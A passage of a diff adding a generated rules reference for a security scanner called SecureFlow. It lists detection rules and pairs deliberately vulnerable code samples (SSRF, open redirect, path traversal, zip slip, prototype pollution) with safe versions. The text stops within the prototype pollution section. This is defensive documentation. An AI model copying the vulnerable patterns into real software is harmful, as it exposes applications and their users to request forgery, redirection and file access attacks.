@@ -1,0 +1,3568 @@
+<!-- GENERATED FILE — DO NOT EDIT MANUALLY. Run: npm run docs:rules -->
+
+# Deterministic Security Rules Reference
+
+SecureFlow runs **75** deterministic security rules offline across application code, dependency manifests, Infrastructure-as-Code templates, and GitHub Actions workflows before or alongside LLM analysis.
+
+Every rule below can be silenced individually in `.secureflow.json` via `disabledRules` or disabled at the family level using its documented configuration flag.
+
+## Disabling Rules in `.secureflow.json`
+
+```json
+{
+  "disabledRules": ["SEC_SSRF", "SEC_COOKIE_MISSING_SAMESITE"],
+  "weakCryptoRulesEnabled": false
+}
+```
+
+## Categories
+
+- [Injection & Web Sinks](#injection-web-sinks) (8 rules)
+- [Authentication, CORS & Cookies](#authentication-cors-cookies) (9 rules)
+- [Cryptography & Secrets](#cryptography-secrets) (8 rules)
+- [Error Handling & Debug Exposure](#error-handling-debug-exposure) (4 rules)
+- [Dangerous Language Patterns](#dangerous-language-patterns) (9 rules)
+- [Supply Chain & Dependencies](#supply-chain-dependencies) (5 rules)
+- [Obfuscation, Outbound & Unicode](#obfuscation-outbound-unicode) (9 rules)
+- [Infrastructure-as-Code (IaC)](#infrastructure-as-code-iac) (18 rules)
+- [GitHub Actions Workflows](#github-actions-workflows) (5 rules)
+
+## Summary Table
+
+| Rule ID                                                                              | CWE      | Severity | Languages                                                                           | Disable Key                                                                                      |
+| ------------------------------------------------------------------------------------ | -------- | -------- | ----------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------ |
+| [`SEC_SSRF`](#secssrf)                                                               | CWE-918  | HIGH     | JavaScript, TypeScript, Python (Flask, Django, FastAPI)                             | `disabledRules: ["SEC_SSRF"]` (or `ssrfRulesEnabled: false`)                                     |
+| [`SEC_OPEN_REDIRECT`](#secopenredirect)                                              | CWE-601  | MEDIUM   | JavaScript, TypeScript (Express), Python (Flask, Django, FastAPI)                   | `disabledRules: ["SEC_OPEN_REDIRECT"]` (or `openRedirectRulesEnabled: false`)                    |
+| [`SEC_PATH_TRAVERSAL`](#secpathtraversal)                                            | CWE-22   | HIGH     | JavaScript, TypeScript (Node.js), Python                                            | `disabledRules: ["SEC_PATH_TRAVERSAL"]` (or `pathTraversalRulesEnabled: false`)                  |
+| [`SEC_ZIP_SLIP`](#seczipslip)                                                        | CWE-22   | HIGH     | JavaScript, TypeScript (Node.js), Python                                            | `disabledRules: ["SEC_ZIP_SLIP"]` (or `pathTraversalRulesEnabled: false`)                        |
+| [`SEC_JS_PROTOTYPE_POLLUTION_DIRECT`](#secjsprototypepollutiondirect)                | CWE-1321 | HIGH     | JavaScript, TypeScript                                                              | `disabledRules: ["SEC_JS_PROTOTYPE_POLLUTION_DIRECT"]` (or `patternRulesEnabled: false`)         |
+| [`SEC_JS_PROTOTYPE_POLLUTION_DYNAMIC_ASSIGN`](#secjsprototypepollutiondynamicassign) | CWE-1321 | HIGH     | JavaScript, TypeScript                                                              | `disabledRules: ["SEC_JS_PROTOTYPE_POLLUTION_DYNAMIC_ASSIGN"]` (or `patternRulesEnabled: false`) |
+| [`SEC_JS_PROTOTYPE_POLLUTION_OBJECT_ASSIGN`](#secjsprototypepollutionobjectassign)   | CWE-1321 | MEDIUM   | JavaScript, TypeScript                                                              | `disabledRules: ["SEC_JS_PROTOTYPE_POLLUTION_OBJECT_ASSIGN"]` (or `patternRulesEnabled: false`)  |
+| [`SEC_REDOS`](#secredos)                                                             | CWE-1333 | HIGH     | JavaScript, TypeScript, Python                                                      | `disabledRules: ["SEC_REDOS"]` (or `redosRulesEnabled: false`)                                   |
+| [`SEC_CORS_WILDCARD_CREDENTIALS`](#seccorswildcardcredentials)                       | CWE-942  | HIGH     | JavaScript, TypeScript (Express), Python (Flask, Django, FastAPI)                   | `disabledRules: ["SEC_CORS_WILDCARD_CREDENTIALS"]` (or `corsCookieRulesEnabled: false`)          |
+| [`SEC_CORS_ORIGIN_REFLECTION`](#seccorsoriginreflection)                             | CWE-942  | HIGH     | JavaScript, TypeScript (Express), Python (Flask, Django, FastAPI)                   | `disabledRules: ["SEC_CORS_ORIGIN_REFLECTION"]` (or `corsCookieRulesEnabled: false`)             |
+| [`SEC_COOKIE_MISSING_HTTPONLY`](#seccookiemissinghttponly)                           | CWE-1004 | MEDIUM   | JavaScript, TypeScript (Express), Python (Flask, Django, FastAPI)                   | `disabledRules: ["SEC_COOKIE_MISSING_HTTPONLY"]` (or `corsCookieRulesEnabled: false`)            |
+| [`SEC_COOKIE_MISSING_SECURE`](#seccookiemissingsecure)                               | CWE-614  | HIGH     | JavaScript, TypeScript (Express), Python (Flask, Django, FastAPI)                   | `disabledRules: ["SEC_COOKIE_MISSING_SECURE"]` (or `corsCookieRulesEnabled: false`)              |
+| [`SEC_COOKIE_MISSING_SAMESITE`](#seccookiemissingsamesite)                           | CWE-1275 | MEDIUM   | JavaScript, TypeScript (Express), Python (Flask, Django, FastAPI)                   | `disabledRules: ["SEC_COOKIE_MISSING_SAMESITE"]` (or `corsCookieRulesEnabled: false`)            |
+| [`SEC_JWT_MISSING_VERIFICATION`](#secjwtmissingverification)                         | CWE-347  | CRITICAL | JavaScript, TypeScript (jsonwebtoken), Python (PyJWT)                               | `disabledRules: ["SEC_JWT_MISSING_VERIFICATION"]` (or `jwtRulesEnabled: false`)                  |
+| [`SEC_JWT_NONE_ALGORITHM`](#secjwtnonealgorithm)                                     | CWE-327  | CRITICAL | JavaScript, TypeScript (jsonwebtoken), Python (PyJWT)                               | `disabledRules: ["SEC_JWT_NONE_ALGORITHM"]` (or `jwtRulesEnabled: false`)                        |
+| [`SEC_JWT_WEAK_LITERAL_SECRET`](#secjwtweakliteralsecret)                            | CWE-798  | CRITICAL | JavaScript, TypeScript (jsonwebtoken), Python (PyJWT)                               | `disabledRules: ["SEC_JWT_WEAK_LITERAL_SECRET"]` (or `jwtRulesEnabled: false`)                   |
+| [`SEC_JWT_EXCESSIVE_EXPIRY`](#secjwtexcessiveexpiry)                                 | CWE-613  | HIGH     | JavaScript, TypeScript (jsonwebtoken), Python (PyJWT)                               | `disabledRules: ["SEC_JWT_EXCESSIVE_EXPIRY"]` (or `jwtRulesEnabled: false`)                      |
+| [`SEC_CRYPTO_WEAK_HASH`](#seccryptoweakhash)                                         | CWE-328  | HIGH     | JavaScript, TypeScript, Python                                                      | `disabledRules: ["SEC_CRYPTO_WEAK_HASH"]` (or `weakCryptoRulesEnabled: false`)                   |
+| [`SEC_CRYPTO_WEAK_CIPHER_OR_ECB`](#seccryptoweakcipherorecb)                         | CWE-327  | CRITICAL | JavaScript, TypeScript, Python                                                      | `disabledRules: ["SEC_CRYPTO_WEAK_CIPHER_OR_ECB"]` (or `weakCryptoRulesEnabled: false`)          |
+| [`SEC_CRYPTO_STATIC_IV`](#seccryptostaticiv)                                         | CWE-329  | HIGH     | JavaScript, TypeScript, Python                                                      | `disabledRules: ["SEC_CRYPTO_STATIC_IV"]` (or `weakCryptoRulesEnabled: false`)                   |
+| [`SEC_CRYPTO_INSECURE_RANDOM`](#seccryptoinsecurerandom)                             | CWE-338  | HIGH     | JavaScript, TypeScript, Python                                                      | `disabledRules: ["SEC_CRYPTO_INSECURE_RANDOM"]` (or `weakCryptoRulesEnabled: false`)             |
+| [`SEC_CRYPTO_WEAK_RSA_KEY`](#seccryptoweakrsakey)                                    | CWE-326  | HIGH     | JavaScript, TypeScript, Python                                                      | `disabledRules: ["SEC_CRYPTO_WEAK_RSA_KEY"]` (or `weakCryptoRulesEnabled: false`)                |
+| [`SEC_DEFAULT_CREDENTIAL_PAIR`](#secdefaultcredentialpair)                           | CWE-798  | HIGH     | Docker Compose, YAML, JSON, Environment Configs, SQL Seeds                          | `disabledRules: ["SEC_DEFAULT_CREDENTIAL_PAIR"]` (or `defaultCredentialRulesEnabled: false`)     |
+| [`SEC_WEAK_DEFAULT_PASSWORD`](#secweakdefaultpassword)                               | CWE-798  | HIGH     | Docker Compose, YAML, JSON, CI Workflows, SQL Seeds                                 | `disabledRules: ["SEC_WEAK_DEFAULT_PASSWORD"]` (or `defaultCredentialRulesEnabled: false`)       |
+| [`SEC_SENSITIVE_FILE_NAME`](#secsensitivefilename)                                   | CWE-200  | HIGH     | All Repositories                                                                    | `disabledRules: ["SEC_SENSITIVE_FILE_NAME"]`                                                     |
+| [`SEC_ERROR_STACK_EXPOSURE`](#secerrorstackexposure)                                 | CWE-209  | HIGH     | JavaScript, TypeScript (Express), Python (Flask, FastAPI)                           | `disabledRules: ["SEC_ERROR_STACK_EXPOSURE"]` (or `errorStackDebugRulesEnabled: false`)          |
+| [`SEC_ERROR_EXCEPTION_EXPOSURE`](#secerrorexceptionexposure)                         | CWE-209  | MEDIUM   | JavaScript, TypeScript (Express), Python (Flask, FastAPI)                           | `disabledRules: ["SEC_ERROR_EXCEPTION_EXPOSURE"]` (or `errorStackDebugRulesEnabled: false`)      |
+| [`SEC_ERROR_DB_EXPOSURE`](#secerrordbexposure)                                       | CWE-209  | HIGH     | JavaScript, TypeScript (Express), Python (Flask, FastAPI)                           | `disabledRules: ["SEC_ERROR_DB_EXPOSURE"]` (or `errorStackDebugRulesEnabled: false`)             |
+| [`SEC_DEBUG_MODE_ENABLED`](#secdebugmodeenabled)                                     | CWE-489  | HIGH     | Python (Flask, Django, FastAPI), JavaScript, TypeScript                             | `disabledRules: ["SEC_DEBUG_MODE_ENABLED"]` (or `errorStackDebugRulesEnabled: false`)            |
+| [`SEC_PY_TLS_VERIFY_DISABLED`](#secpytlsverifydisabled)                              | CWE-295  | CRITICAL | Python                                                                              | `disabledRules: ["SEC_PY_TLS_VERIFY_DISABLED"]` (or `patternRulesEnabled: false`)                |
+| [`SEC_PY_UNSAFE_YAML_LOAD`](#secpyunsafeyamlload)                                    | CWE-502  | HIGH     | Python                                                                              | `disabledRules: ["SEC_PY_UNSAFE_YAML_LOAD"]` (or `patternRulesEnabled: false`)                   |
+| [`SEC_PY_UNSAFE_PICKLE`](#secpyunsafepickle)                                         | CWE-502  | CRITICAL | Python                                                                              | `disabledRules: ["SEC_PY_UNSAFE_PICKLE"]` (or `patternRulesEnabled: false`)                      |
+| [`SEC_PY_DEBUG_ENABLED`](#secpydebugenabled)                                         | CWE-489  | HIGH     | Python                                                                              | `disabledRules: ["SEC_PY_DEBUG_ENABLED"]` (or `patternRulesEnabled: false`)                      |
+| [`SEC_JS_TLS_REJECT_UNAUTHORIZED`](#secjstlsrejectunauthorized)                      | CWE-295  | CRITICAL | JavaScript, TypeScript                                                              | `disabledRules: ["SEC_JS_TLS_REJECT_UNAUTHORIZED"]` (or `patternRulesEnabled: false`)            |
+| [`SEC_JS_EVAL_USAGE`](#secjsevalusage)                                               | CWE-95   | HIGH     | JavaScript, TypeScript                                                              | `disabledRules: ["SEC_JS_EVAL_USAGE"]` (or `patternRulesEnabled: false`)                         |
+| [`SEC_JS_DANGEROUS_INNER_HTML`](#secjsdangerousinnerhtml)                            | CWE-79   | HIGH     | JavaScript, TypeScript                                                              | `disabledRules: ["SEC_JS_DANGEROUS_INNER_HTML"]` (or `patternRulesEnabled: false`)               |
+| [`SEC_SHELL_CHMOD_777`](#secshellchmod777)                                           | CWE-732  | HIGH     | Shell, Bash                                                                         | `disabledRules: ["SEC_SHELL_CHMOD_777"]` (or `patternRulesEnabled: false`)                       |
+| [`SEC_SHELL_CURL_PIPE_SH`](#secshellcurlpipesh)                                      | CWE-494  | CRITICAL | Shell, Bash                                                                         | `disabledRules: ["SEC_SHELL_CURL_PIPE_SH"]` (or `patternRulesEnabled: false`)                    |
+| [`DEPENDENCY_TYPOSQUAT`](#dependencytyposquat)                                       | CWE-1104 | HIGH     | npm (package.json, lockfiles), Python (requirements.txt)                            | `disabledRules: ["DEPENDENCY_TYPOSQUAT"]`                                                        |
+| [`DEPENDENCY_GIT_OR_TARBALL`](#dependencygitortarball)                               | CWE-829  | HIGH     | npm (package.json, lockfiles), Python (requirements.txt)                            | `disabledRules: ["DEPENDENCY_GIT_OR_TARBALL"]`                                                   |
+| [`DEPENDENCY_LIFECYCLE_SCRIPT`](#dependencylifecyclescript)                          | CWE-506  | HIGH     | npm (package.json)                                                                  | `disabledRules: ["DEPENDENCY_LIFECYCLE_SCRIPT"]`                                                 |
+| [`SEC_LICENSE_DENIED`](#seclicensedenied)                                            | CWE-1104 | HIGH     | npm (package.json, lockfiles), Python (requirements.txt, Pipfile.lock, poetry.lock) | `disabledRules: ["SEC_LICENSE_DENIED"]` (or `licenses.enabled: false`)                           |
+| [`SEC_LICENSE_UNKNOWN`](#seclicenseunknown)                                          | CWE-1104 | LOW      | npm (package.json, lockfiles), Python (requirements.txt, Pipfile.lock, poetry.lock) | `disabledRules: ["SEC_LICENSE_UNKNOWN"]` (or `licenses.reportUnknown: false`)                    |
+| [`SEC_OBFUSC_DECODE_EXECUTE`](#secobfuscdecodeexecute)                               | CWE-506  | HIGH     | JavaScript, TypeScript, Python                                                      | `disabledRules: ["SEC_OBFUSC_DECODE_EXECUTE"]`                                                   |
+| [`SEC_OBFUSC_LONG_BASE64_BLOB`](#secobfusclongbase64blob)                            | CWE-506  | MEDIUM   | All Source Files (excluding lockfiles & small data URIs)                            | `disabledRules: ["SEC_OBFUSC_LONG_BASE64_BLOB"]`                                                 |
+| [`SEC_OBFUSC_LONG_HEX_BLOB`](#secobfusclonghexblob)                                  | CWE-506  | MEDIUM   | All Source Files (excluding lockfiles)                                              | `disabledRules: ["SEC_OBFUSC_LONG_HEX_BLOB"]`                                                    |
+| [`SEC_OUTBOUND_RAW_IP`](#secoutboundrawip)                                           | CWE-200  | MEDIUM   | All Source Files                                                                    | `disabledRules: ["SEC_OUTBOUND_RAW_IP"]`                                                         |
+| [`SEC_OUTBOUND_URL_SHORTENER`](#secoutboundurlshortener)                             | CWE-829  | MEDIUM   | All Source Files                                                                    | `disabledRules: ["SEC_OUTBOUND_URL_SHORTENER"]`                                                  |
+| [`SEC_OUTBOUND_PASTE_SITE`](#secoutboundpastesite)                                   | CWE-829  | MEDIUM   | All Source Files                                                                    | `disabledRules: ["SEC_OUTBOUND_PASTE_SITE"]`                                                     |
+| [`SEC_UNICODE_BIDI_CONTROL`](#secunicodebidicontrol)                                 | CWE-1007 | HIGH     | All Source Files                                                                    | `disabledRules: ["SEC_UNICODE_BIDI_CONTROL"]` (or `unicodeRulesEnabled: false`)                  |
+| [`SEC_UNICODE_ZERO_WIDTH`](#secunicodezerowidth)                                     | CWE-1007 | HIGH     | All Source Files                                                                    | `disabledRules: ["SEC_UNICODE_ZERO_WIDTH"]` (or `unicodeRulesEnabled: false`)                    |
+| [`SEC_UNICODE_HOMOGLYPH_IDENTIFIER`](#secunicodehomoglyphidentifier)                 | CWE-1007 | HIGH     | All Source Files (excluding i18n/docs)                                              | `disabledRules: ["SEC_UNICODE_HOMOGLYPH_IDENTIFIER"]` (or `unicodeRulesEnabled: false`)          |
+| [`IAC_DOCKERFILE_USER_ROOT`](#iacdockerfileuserroot)                                 | CWE-250  | HIGH     | Dockerfile                                                                          | `disabledRules: ["IAC_DOCKERFILE_USER_ROOT"]` (or `iacRulesEnabled: false`)                      |
+| [`IAC_K8S_PRIVILEGED_CONTAINER`](#iack8sprivilegedcontainer)                         | CWE-250  | HIGH     | Kubernetes YAML                                                                     | `disabledRules: ["IAC_K8S_PRIVILEGED_CONTAINER"]` (or `iacRulesEnabled: false`)                  |
+| [`IAC_K8S_HOSTPATH_VOLUME`](#iack8shostpathvolume)                                   | CWE-732  | HIGH     | Kubernetes YAML                                                                     | `disabledRules: ["IAC_K8S_HOSTPATH_VOLUME"]` (or `iacRulesEnabled: false`)                       |
+| [`IAC_LATEST_IMAGE_TAG`](#iaclatestimagetag)                                         | CWE-829  | MEDIUM   | Dockerfile, Kubernetes YAML                                                         | `disabledRules: ["IAC_LATEST_IMAGE_TAG"]` (or `iacRulesEnabled: false`)                          |
+| [`IAC_TF_OPEN_INGRESS`](#iactfopeningress)                                           | CWE-284  | HIGH     | Terraform (.tf)                                                                     | `disabledRules: ["IAC_TF_OPEN_INGRESS"]` (or `iacRulesEnabled: false`)                           |
+| [`IAC_TF_PUBLIC_S3_ACL`](#iactfpublics3acl)                                          | CWE-732  | HIGH     | Terraform (.tf)                                                                     | `disabledRules: ["IAC_TF_PUBLIC_S3_ACL"]` (or `iacRulesEnabled: false`)                          |
+| [`IAC_TF_UNENCRYPTED_STORAGE`](#iactfunencryptedstorage)                             | CWE-311  | HIGH     | Terraform (.tf)                                                                     | `disabledRules: ["IAC_TF_UNENCRYPTED_STORAGE"]` (or `iacRulesEnabled: false`)                    |
+| [`IAC_DOCKER_SOCKET_MOUNT`](#iacdockersocketmount)                                   | CWE-250  | CRITICAL | Docker Compose, Kubernetes YAML                                                     | `disabledRules: ["IAC_DOCKER_SOCKET_MOUNT"]` (or `iacRulesEnabled: false`)                       |
+| [`IAC_CONTAINER_HOST_NAMESPACE`](#iaccontainerhostnamespace)                         | CWE-250  | HIGH     | Docker Compose, Kubernetes YAML                                                     | `disabledRules: ["IAC_CONTAINER_HOST_NAMESPACE"]` (or `iacRulesEnabled: false`)                  |
+| [`IAC_K8S_PRIVILEGE_ESCALATION_OR_CAP`](#iack8sprivilegeescalationorcap)             | CWE-250  | HIGH     | Kubernetes YAML                                                                     | `disabledRules: ["IAC_K8S_PRIVILEGE_ESCALATION_OR_CAP"]` (or `iacRulesEnabled: false`)           |
+| [`IAC_TF_IAM_WILDCARD_POLICY`](#iactfiamwildcardpolicy)                              | CWE-732  | HIGH     | Terraform (.tf)                                                                     | `disabledRules: ["IAC_TF_IAM_WILDCARD_POLICY"]` (or `iacRulesEnabled: false`)                    |
+| [`IAC_IAM_WILDCARD_FULL_ADMIN`](#iaciamwildcardfulladmin)                            | CWE-269  | CRITICAL | IAM JSON, YAML, Terraform (.tf)                                                     | `disabledRules: ["IAC_IAM_WILDCARD_FULL_ADMIN"]` (or `iacRulesEnabled: false`)                   |
+| [`IAC_IAM_WILDCARD_PRINCIPAL_NO_CONDITIONS`](#iaciamwildcardprincipalnoconditions)   | CWE-284  | HIGH     | IAM JSON, YAML                                                                      | `disabledRules: ["IAC_IAM_WILDCARD_PRINCIPAL_NO_CONDITIONS"]` (or `iacRulesEnabled: false`)      |
+| [`IAC_IAM_PASSROLE_WILDCARD`](#iaciampassrolewildcard)                               | CWE-269  | HIGH     | IAM JSON, Terraform (.tf)                                                           | `disabledRules: ["IAC_IAM_PASSROLE_WILDCARD"]` (or `iacRulesEnabled: false`)                     |
+| [`IAC_K8S_CLUSTER_ADMIN_OR_WILDCARD_RBAC`](#iack8sclusteradminorwildcardrbac)        | CWE-269  | CRITICAL | Kubernetes RBAC YAML                                                                | `disabledRules: ["IAC_K8S_CLUSTER_ADMIN_OR_WILDCARD_RBAC"]` (or `iacRulesEnabled: false`)        |
+| [`IAC_DOCKERFILE_SECRET_ENV_ARG`](#iacdockerfilesecretenvarg)                        | CWE-798  | HIGH     | Dockerfile                                                                          | `disabledRules: ["IAC_DOCKERFILE_SECRET_ENV_ARG"]` (or `iacRulesEnabled: false`)                 |
+| [`IAC_DOCKERFILE_CURL_PIPE_SHELL`](#iacdockerfilecurlpipeshell)                      | CWE-494  | HIGH     | Dockerfile                                                                          | `disabledRules: ["IAC_DOCKERFILE_CURL_PIPE_SHELL"]` (or `iacRulesEnabled: false`)                |
+| [`IAC_COMPOSE_PRIVILEGED_CONTAINER`](#iaccomposeprivilegedcontainer)                 | CWE-250  | HIGH     | Docker Compose                                                                      | `disabledRules: ["IAC_COMPOSE_PRIVILEGED_CONTAINER"]` (or `iacRulesEnabled: false`)              |
+| [`WORKFLOW_PULL_REQUEST_TARGET_CHECKOUT`](#workflowpullrequesttargetcheckout)        | CWE-94   | CRITICAL | GitHub Actions YAML                                                                 | `disabledRules: ["WORKFLOW_PULL_REQUEST_TARGET_CHECKOUT"]`                                       |
+| [`WORKFLOW_SCRIPT_INJECTION`](#workflowscriptinjection)                              | CWE-94   | HIGH     | GitHub Actions YAML                                                                 | `disabledRules: ["WORKFLOW_SCRIPT_INJECTION"]`                                                   |
+| [`WORKFLOW_UNPINNED_ACTION`](#workflowunpinnedaction)                                | CWE-829  | MEDIUM   | GitHub Actions YAML                                                                 | `disabledRules: ["WORKFLOW_UNPINNED_ACTION"]`                                                    |
+| [`WORKFLOW_PERMISSIONS_BROAD_OR_MISSING`](#workflowpermissionsbroadormissing)        | CWE-250  | HIGH     | GitHub Actions YAML                                                                 | `disabledRules: ["WORKFLOW_PERMISSIONS_BROAD_OR_MISSING"]`                                       |
+| [`WORKFLOW_SECRETS_INHERIT_THIRD_PARTY`](#workflowsecretsinheritthirdparty)          | CWE-200  | HIGH     | GitHub Actions YAML                                                                 | `disabledRules: ["WORKFLOW_SECRETS_INHERIT_THIRD_PARTY"]`                                        |
+
+## Injection & Web Sinks
+
+### SEC_SSRF
+
+**Server-Side Request Forgery (SSRF)**
+
+Detects outbound HTTP requests (fetch, axios, requests, httpx, urllib) targeting unvalidated request parameters or cloud metadata endpoints.
+
+- **CWE:** `CWE-918`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript, Python (Flask, Django, FastAPI)
+- **Disable:** `disabledRules: ["SEC_SSRF"]` (family flag: `ssrfRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/ssrf-javascript.vulnerable.ts`](../src/lib/rules/fixtures/ssrf-javascript.vulnerable.ts)):
+
+```ts
+import express, { Request, Response } from "express";
+import axios from "axios";
+import http from "http";
+
+const app = express();
+
+// Vulnerable 1: Direct req.query.url in axios.get
+app.get("/proxy", async (req: Request, res: Response) => {
+  const response = await axios.get(req.query.url as string);
+  res.send(response.data);
+});
+
+// Vulnerable 2: fetch() with variable derived from request body
+app.post("/webhook", async (req: Request, res: Response) => {
+  const webhookUrl = req.body.webhookUrl;
+  const result = await fetch(webhookUrl, { method: "POST" });
+  res.json({ ok: result.ok });
+});
+
+// Vulnerable 3: http.get() with image_url from request query
+app.get("/avatar", (req: Request, res: Response) => {
+  const imageUrl = req.query.image_url as string;
+  http.get(imageUrl, (stream) => {
+    stream.pipe(res);
+... (truncated; see src/lib/rules/fixtures/ssrf-javascript.vulnerable.ts)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/ssrf-javascript.safe.ts`](../src/lib/rules/fixtures/ssrf-javascript.safe.ts)):
+
+```ts
+import express, { Request, Response } from "express";
+import axios from "axios";
+import http from "http";
+import { isPrivateIPv4 } from "@/lib/queue/outbound-dispatch";
+
+const app = express();
+
+const ALLOWED_DOMAINS = ["api.example.com", "hooks.slack.com"];
+
+function isAllowedHost(url: string): boolean {
+  try {
+    const parsed = new URL(url);
+    return ALLOWED_DOMAINS.includes(parsed.hostname);
+  } catch {
+    return false;
+  }
+}
+
+// Safe 1: Constant literal URL in fetch
+app.get("/health", async (_req: Request, res: Response) => {
+  const result = await fetch("https://api.github.com/zen");
+  res.send(await result.text());
+});
+
+... (truncated; see src/lib/rules/fixtures/ssrf-javascript.safe.ts)
+```
+
+### SEC_OPEN_REDIRECT
+
+**Unvalidated Open Redirect**
+
+Flags HTTP redirect responses whose target URL is derived from unvalidated query/body parameters without host or route allowlist validation.
+
+- **CWE:** `CWE-601`
+- **Severity:** `MEDIUM`
+- **Languages:** JavaScript, TypeScript (Express), Python (Flask, Django, FastAPI)
+- **Disable:** `disabledRules: ["SEC_OPEN_REDIRECT"]` (family flag: `openRedirectRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/open-redirect-express.vulnerable.ts`](../src/lib/rules/fixtures/open-redirect-express.vulnerable.ts)):
+
+```ts
+import express, { type Request, type Response } from "express";
+
+const app = express();
+
+// Vulnerable 1: Direct req.query.next redirect in Express
+app.get("/login", (req: Request, res: Response) => {
+  res.redirect(req.query.next as string);
+});
+
+// Vulnerable 2: Intermediate returnUrl variable without validation
+app.get("/logout", (req: Request, res: Response) => {
+  const returnUrl = req.query.returnUrl as string;
+  res.redirect(returnUrl);
+});
+
+// Vulnerable 3: Response.redirect with request parameter
+export async function handleRedirect(req: Request) {
+  const target = req.query.redirect as string;
+  return Response.redirect(target);
+}
+```
+
+**Safe example** ([`src/lib/rules/fixtures/open-redirect-express.safe.ts`](../src/lib/rules/fixtures/open-redirect-express.safe.ts)):
+
+```ts
+import express, { Request, Response } from "express";
+
+const app = express();
+
+const ALLOWED_DOMAINS = ["example.com", "app.example.com"];
+
+function isValidRedirect(url: string): boolean {
+  try {
+    const parsed = new URL(url, "https://example.com");
+    return ALLOWED_DOMAINS.includes(parsed.hostname);
+  } catch {
+    return false;
+  }
+}
+
+// Safe 1: Constant literal redirect
+app.get("/home", (_req: Request, res: Response) => {
+  res.redirect("/dashboard");
+});
+
+// Safe 2: Constant status code and literal URL
+app.get("/old-portal", (_req: Request, res: Response) => {
+  res.redirect(301, "/new-portal");
+});
+... (truncated; see src/lib/rules/fixtures/open-redirect-express.safe.ts)
+```
+
+### SEC_PATH_TRAVERSAL
+
+**Path Traversal in Filesystem Sinks**
+
+Detects file reads, writes, or downloads passing user-controlled paths without canonicalization and root-directory prefix containment checks.
+
+- **CWE:** `CWE-22`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript (Node.js), Python
+- **Disable:** `disabledRules: ["SEC_PATH_TRAVERSAL"]` (family flag: `pathTraversalRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/path-traversal-node.vulnerable.ts`](../src/lib/rules/fixtures/path-traversal-node.vulnerable.ts)):
+
+```ts
+import fs from "node:fs";
+import path from "node:path";
+
+declare const AdmZip: new (filePath: string) => {
+  extractAllTo: (targetPath: string, overwrite?: boolean) => void;
+};
+declare const unzipper: {
+  Extract: (opts: { path: string }) => NodeJS.WritableStream;
+};
+declare const tar: {
+  extract: (opts: { file: string; cwd: string }) => Promise<void>;
+};
+
+const UPLOAD_DIR = "/var/app/uploads";
+
+interface RequestLike {
+  query: Record<string, string | undefined>;
+  params: Record<string, string | undefined>;
+  file?: { path: string };
+}
+
+interface ResponseLike {
+  sendFile: (p: string) => void;
+}
+... (truncated; see src/lib/rules/fixtures/path-traversal-node.vulnerable.ts)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/path-traversal-node.safe.ts`](../src/lib/rules/fixtures/path-traversal-node.safe.ts)):
+
+```ts
+import fs from "node:fs";
+import path from "node:path";
+
+declare const AdmZip: new (filePath: string) => {
+  extractAllTo: (targetPath: string, overwrite?: boolean) => void;
+};
+declare const tar: {
+  extract: (opts: {
+    file: string;
+    cwd: string;
+    filter?: (entry: string) => boolean;
+  }) => Promise<void>;
+};
+
+const BASE_DIR = "/var/app/uploads";
+const DEFAULT_SCHEMA_PATH = "/etc/app/schema.json";
+
+interface RequestLike {
+  query: Record<string, string | undefined>;
+  params: Record<string, string | undefined>;
+}
+
+interface ResponseLike {
+  sendFile: (p: string) => void;
+... (truncated; see src/lib/rules/fixtures/path-traversal-node.safe.ts)
+```
+
+### SEC_ZIP_SLIP
+
+**Zip Slip / Unsafe Archive Extraction**
+
+Flags archive extraction calls (adm-zip, tar, zipfile, tarfile.extractall) that extract entries without validating destination path containment.
+
+- **CWE:** `CWE-22`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript (Node.js), Python
+- **Disable:** `disabledRules: ["SEC_ZIP_SLIP"]` (family flag: `pathTraversalRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/fixtures/path-traversal-python.vulnerable.py`](../src/lib/rules/fixtures/path-traversal-python.vulnerable.py)):
+
+```python
+import os
+import tarfile
+import zipfile
+from pathlib import Path
+from flask import request, send_file
+
+UPLOAD_DIR = "/var/app/uploads"
+
+
+def read_user_file():
+    filename = request.args.get("file", "")
+    return open(os.path.join(UPLOAD_DIR, filename), "r").read()
+
+
+def download_report(filename: str):
+    report_path = os.path.join(UPLOAD_DIR, filename)
+    return send_file(report_path)
+
+
+def read_doc_via_pathlib():
+    doc = request.args.get("doc", "")
+    return Path(doc).read_text()
+
+
+... (truncated; see src/lib/rules/fixtures/path-traversal-python.vulnerable.py)
+```
+
+**Safe example** ([`src/lib/rules/fixtures/path-traversal-python.safe.py`](../src/lib/rules/fixtures/path-traversal-python.safe.py)):
+
+```python
+import os
+import tarfile
+import zipfile
+from flask import request, send_file
+
+UPLOAD_DIR = "/var/app/uploads"
+DEFAULT_CONFIG_PATH = "/etc/app/config.json"
+
+
+def read_constant_config():
+    with open(DEFAULT_CONFIG_PATH, "r") as fh:
+        return fh.read()
+
+
+def read_validated_user_file():
+    base_dir = os.path.realpath(UPLOAD_DIR)
+    requested = request.args.get("file", "")
+    resolved = os.path.realpath(os.path.join(base_dir, requested))
+    if os.path.commonpath([base_dir, resolved]) != base_dir:
+        raise ValueError("Invalid file path")
+    with open(resolved, "r") as fh:
+        return fh.read()
+
+
+... (truncated; see src/lib/rules/fixtures/path-traversal-python.safe.py)
+```
+
+### SEC_JS_PROTOTYPE_POLLUTION_DIRECT
+
+**Direct Prototype Property Mutation**
+
+Detects direct assignments to **proto**, constructor.prototype, or Object.prototype bracket keys.
+
+- **CWE:** `CWE-1321`
+- **Severity:** `HIGH`
+- **Languages:** JavaScript, TypeScript
+- **Disable:** `disabledRules: ["SEC_JS_PROTOTYPE_POLLUTION_DIRECT"]` (family flag: `patternRulesEnabled: false`)
+
+**Vulnerable example** ([`src/lib/rules/prototype-pollution-rules.test.ts`](../src/lib/rules/prototype-pollution-rules.test.ts)):
+
+```ts
+obj["__proto__"]["isAdmin"] = true;
+```
+
+**Safe example** ([`src/lib/rules/prototype-pollution-rules.test.ts`](../src/lib/rules/prototype-pollution-rules.test.ts)):
+
+```ts
+const store = new Map<string, boolean>();
+store.set("isAdmin", true);
+```
+
